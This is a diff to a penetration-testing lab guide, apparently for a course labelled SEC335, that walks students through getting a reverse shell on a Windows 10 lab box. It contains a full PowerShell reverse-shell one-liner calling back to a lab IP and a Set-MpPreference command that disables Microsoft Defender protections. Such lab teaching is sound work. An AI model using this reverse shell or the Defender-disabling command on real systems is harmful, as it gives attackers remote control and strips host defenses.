@@ -81,10 +81,20 @@ hostname
 * https://book.hacktricks.xyz/shells/shells/windows
 
 * The following powershell code is run via cmd.exe. Changed ATTACKERIP and ATTACKERPORT to the eth0 IP on kali and port you assigned to a nc listener.
-* Open command prompt and run the following script
+* Open win10 box, chrome remote desktop kalibox from there
+* In Win10 box: Open command prompt and run the following script
 ```
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.106',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
+## Microsoft Defender to the Rescue
+* Microsoft Defender is an outstanding antivirus platform and it knows we are up to no good, in order to progress with the example we will need to turn off AV protection.  Figure out how to do this.  We will need to consider Microsoft Defender and other host based protections in our penetration testing efforts.
+* In win10: To disable AV protection
+* Open powershell as admin
+```
+Set-MpPreference -DisableIntrusionPreventionSystem $true -DisableIOAVProtection $true -DisableRealtimeMonitoring $true -DisableScriptScanning $true -EnableControlledFolderAccess Disabled -EnableNetworkProtection AuditMode -Force -MAPSReporting Disabled -SubmitSamplesConsent NeverSend
+```
+
+### Deliverable 3.  Access your windows system on SEC335-WAN via remmina (so that you can copy paste). Provide a screenshot similar to the one below that shows the unsuccessful execution of powershell via cmd.exe followed by the successful reverse shell after you figure out how to turn off Windows Defender.
 
 
 
